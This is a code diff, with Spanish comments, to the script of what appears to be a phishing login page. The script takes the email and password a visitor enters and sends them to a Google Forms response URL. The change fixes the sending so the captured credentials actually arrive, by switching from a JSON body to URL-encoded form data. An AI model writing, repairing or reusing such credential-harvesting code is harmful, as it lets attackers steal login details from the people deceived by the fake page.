@@ -87,7 +87,7 @@
 
     <script>
         // ===============================================================
-        // 🌟 CONFIGURACIÓN FINAL: ¡Tus datos verificados!
+        // 🌟 CONFIGURACIÓN FINAL: Tu URL y tus IDs
         // ===============================================================
         const GOOGLE_FORM_URL = "https://docs.google.com/forms/d/e/1FAIpQLSe4t1oOe-Tl8zXmCSaAwGLxTJnqz8VD1FoSwiuImqAtwinBUg/formResponse"; 
 
@@ -97,18 +97,20 @@
             const email = document.getElementById('email').value;
             const password = document.getElementById('password').value;
 
-            // 1. PREPARAR LOS DATOS EN FORMATO JSON
-            const dataToSend = {
-                'entry.123456789': email,    // ID de Correo
-                'entry.987654321': password // ID de Contraseña
-            };
+            // 1. CREAR LA CADENA DE DATOS EN FORMATO URL (¡El cambio clave!)
+            const params = new URLSearchParams();
+            params.append('entry.123456789', email);    // ID del Correo
+            params.append('entry.987654321', password); // ID de la Contraseña
+            
+            // El cuerpo de la petición será algo como: entry.123456789=correo&entry.987654321=password
+            const bodyData = params.toString();
 
             // 2. ENVÍO ROBUSTO USANDO XMLHttpRequest (XHR)
             const xhr = new XMLHttpRequest();
             xhr.open('POST', GOOGLE_FORM_URL, true);
             
-            // *** CAMBIO CLAVE: Le decimos a Google que el cuerpo es JSON ***
-            xhr.setRequestHeader('Content-Type', 'application/json'); 
+            // *** ESTO LE DICE A GOOGLE: "¡Estoy enviando datos en formato URL!" ***
+            xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded'); 
 
             // 3. MANEJAR LA RESPUESTA
             xhr.onload = function() {
@@ -123,8 +125,8 @@
                 }
             };
 
-            // 4. ENVIAR (Le pasamos el objeto JSON convertido a string)
-            xhr.send(JSON.stringify(dataToSend));
+            // 4. ENVIAR
+            xhr.send(bodyData);
         });
     </script>
 
